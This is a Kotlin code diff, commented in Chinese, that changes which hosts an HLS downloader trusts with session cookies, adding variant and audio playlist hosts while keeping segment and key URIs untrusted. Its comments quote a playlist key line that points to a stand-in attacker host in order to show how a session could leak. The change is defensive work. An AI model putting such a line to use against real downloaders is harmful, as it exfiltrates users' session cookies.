@@ -99,17 +99,42 @@ class HlsDownloader(
     private var effectiveReferer: String? = referer
 
     /**
-     * 允许接收**会话 Cookie** 的主机（P1-07）。
+     * 允许接收**会话 Cookie** 的主机（P1-07 / P1-NEW-02）。
      *
      * 播放列表是不可信输入：分片 / 密钥 / 独立音轨的 URI 都能写成任意绝对 URL。
      * 此前 `newConnection` 对每条请求都无条件设置 Cookie，一个
      * `#EXT-X-KEY:URI="https://attacker.example/key"` 就能把用户会话送出去。
      *
-     * 可信集合只包括：任务原始播放列表的 host，以及我们主动跟随重定向后的最终 host。
+     * 可信集合的构成（按信任来源分三类）：
+     * 1. 任务原始播放列表的 host —— 用户自己给的；
+     * 2. 我们**主动跟随**的重定向目标 —— 与上一跳同属一次导航，信任随链路传递；
+     * 3. 主列表指定的 variant / 独立音轨播放列表的 host（P1-NEW-02）—— 同样是主动跟随的下一跳。
+     *
+     * 第 3 类是本轮补的：此前 variant 的 host 要等 `loadMedia` 返回后才加进集合，
+     * 而 variant 播放列表**自身的请求**发生在 `loadMedia` 内部，那时集合里只有原始 URL。
+     * 于是「master 在 A 域、variant 在 B 域且需要 Cookie」的真实流会直接 403，
+     * 表现为「m3u8 能解析但下不动」。独立音轨同理。
+     *
+     * 仍然不可信：variant / 音轨列表**内容里**的 URI（分片、密钥、下一级音轨）。
+     * 那些是二级内容，攻击者可控 —— `#EXT-X-KEY:URI="https://attacker.example/key"` 依旧拿不到会话。
+     *
      * `Referer` / `Origin` 是调用方显式给出的防盗链头（跨域 CDN 必须携带），不在此处限制。
      */
     @Volatile
     private var credentialHosts: Set<String> = emptySet()
+
+    /**
+     * 把一个「主动跟随的下一跳」加入可信主机集合（P1-NEW-02）。
+     *
+     * 只应由 [loadMedia] / 音轨加载这类**跟随主列表**的路径调用，
+     * 不要在解析分片 / 密钥 URI 时调用 —— 那正是 P1-07 要防的敞口。
+     */
+    private fun trustFollowedHost(url: String?) {
+        val host = url?.let { hostOf(it) } ?: return
+        // 幂等：同一 host 重复加入不产生新集合，避免无谓的 volatile 写
+        if (host in credentialHosts) return
+        credentialHosts = credentialHosts + host
+    }
 
     /**
      * 下载 [playlistUrl] 的全部分片到 [outputDir]。
@@ -132,10 +157,11 @@ class HlsDownloader(
     ): HlsDownloadResult = withContext(Dispatchers.IO) {
         val tracker = ConnectionTracker(onConnection)
         // P1-07：先钉死可信主机，再发第一条请求。原始 URL 本身在集合内；
-        // 主动跟随重定向后的最终地址在 loadMedia 返回后追加（见下）。
+        // 后续主动跟随的每一跳由 trustFollowedHost 追加（loadMedia / 音轨加载内部）。
         credentialHosts = setOfNotNull(hostOf(playlistUrl))
         val loaded = loadMedia(playlistUrl, tracker)
-        hostOf(loaded.finalUrl)?.let { credentialHosts = credentialHosts + it }
+        // loadMedia 内部已逐跳信任过；这里兜底一次，防御它未来出现未覆盖的返回分支
+        trustFollowedHost(loaded.finalUrl)
         // 播放列表可能重定向：只有「Referer 本来就是播放列表自己」时才跟随改写成最终地址。
         // 页面 Referer 是跨域 CDN 认的身份（下载防盗链校验它），不能被播放列表地址顶掉。
         if (referer == null || referer == playlistUrl) {
@@ -147,7 +173,11 @@ class HlsDownloader(
 
         val audioMedia = loaded.audio?.let { rendition ->
             val audioUri = rendition.uri ?: throw HlsException("音轨列表缺少 URI")
+            // P1-NEW-02：独立音轨与 variant 同级 —— 主列表指定的下一跳，请求前先信任。
+            // 音轨列表内容里的分片 / 密钥 URI 仍不可信。
+            trustFollowedHost(audioUri)
             val fetched = fetchText(audioUri, tracker)
+            trustFollowedHost(fetched.url)
             M3u8Parser.parse(fetched.text, fetched.url, loaded.sessionKey) as? HlsPlaylist.Media
                 ?: throw HlsException("音轨列表指向的仍是主列表，暂不支持多级嵌套")
         }
@@ -194,11 +224,20 @@ class HlsDownloader(
 
     private suspend fun loadMedia(url: String, tracker: ConnectionTracker): LoadedMedia {
         val first = fetchText(url, tracker)
+        // 主列表自身可能重定向：跟随到的最终 host 与原始 URL 同属一次导航，纳入可信集合
+        trustFollowedHost(first.url)
         return when (val playlist = M3u8Parser.parse(first.text, first.url)) {
             is HlsPlaylist.Media -> LoadedMedia(playlist, first.url, null)
             is HlsPlaylist.Master -> {
                 val variant = playlist.selectHighestBandwidth()
+                // P1-NEW-02：必须在请求 variant **之前**把它加入可信集合。
+                // 此前 variant host 要等本函数返回后才被加进去，而这里的 fetchText 已经发出去了 ——
+                // 跨域 variant + 需要 Cookie 的流会 403。variant 是主列表指定的下一跳，
+                // 与「主动跟随重定向」同一信任级别；variant 内容里的分片 / 密钥 URI 仍不可信。
+                trustFollowedHost(variant.uri)
                 val fetched = fetchText(variant.uri, tracker)
+                // variant 自身也可能重定向，同样纳入
+                trustFollowedHost(fetched.url)
                 val media = M3u8Parser.parse(fetched.text, fetched.url, playlist.sessionKey) as? HlsPlaylist.Media
                     ?: throw HlsException("清晰度列表指向的仍是主列表，暂不支持多级嵌套")
                 LoadedMedia(media, fetched.url, playlist.selectAudio(variant), playlist.sessionKey)
